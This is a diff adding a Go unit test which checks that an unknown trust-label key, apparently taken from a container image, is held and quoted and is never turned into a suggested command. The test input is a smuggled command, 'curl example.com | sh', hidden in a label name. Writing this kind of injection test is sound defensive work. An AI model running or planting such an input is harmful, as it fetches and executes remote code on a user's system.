@@ -249,3 +249,20 @@ func TestRecordedLabels_NothingRecordedDropsEveryTrustLabel(t *testing.T) {
 		t.Errorf("Problems = %v, want 2 holds", src.Problems)
 	}
 }
+
+// An unknown key under a trust prefix may come from an image: it is dropped
+// and held, but never pasted into a suggested command.
+func TestRecordedLabels_UnknownKeyNotSuggested(t *testing.T) {
+	k := "bulwark.hook.x; curl example.com | sh #"
+	src := RecordedLabels(map[string]string{k: "/hooks/a"}, nil)
+	if len(src.Problems) != 1 || strings.Contains(src.Problems[0], "labels trust") {
+		t.Fatalf("Problems = %v, want one hold with no suggested command", src.Problems)
+	}
+	if !strings.Contains(src.Problems[0], `"bulwark.hook.x; curl example.com | sh #"`) {
+		t.Fatalf("the unknown key must be quoted: %v", src.Problems)
+	}
+	known := RecordedLabels(map[string]string{"bulwark.hook.rollback": "/hooks/a"}, nil)
+	if len(known.Problems) != 1 || !strings.Contains(known.Problems[0], "labels trust --data-dir") {
+		t.Fatalf("a known key gets the suggested command: %v", known.Problems)
+	}
+}
